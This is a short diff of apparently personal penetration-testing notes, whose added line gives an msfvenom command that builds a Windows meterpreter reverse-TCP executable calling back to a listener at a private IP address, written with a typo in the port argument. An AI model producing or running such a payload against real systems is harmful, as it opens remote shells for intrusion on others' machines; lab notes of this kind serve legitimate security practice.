@@ -36,3 +36,5 @@ L3> download zip file
  sudo update-alternatives --config java
 
 http://127.0.0.1:22533
+
+Meta> msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.222.228 LPORT-8080 -f exe -o payload.exe
